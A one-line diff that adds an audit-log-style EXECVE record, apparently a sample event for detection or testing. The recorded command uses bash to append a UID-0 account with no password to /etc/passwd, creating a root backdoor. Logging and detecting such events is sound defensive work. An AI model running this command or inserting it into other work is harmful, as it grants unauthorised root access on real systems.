@@ -1,0 +1,1 @@
+{"type": "EXECVE", "comm": "bash", "a0": "bash", "a1": "-c", "a2": "echo 'pwn::0:0:root:/root:/bin/bash' >> /etc/passwd", "key": "exec"}
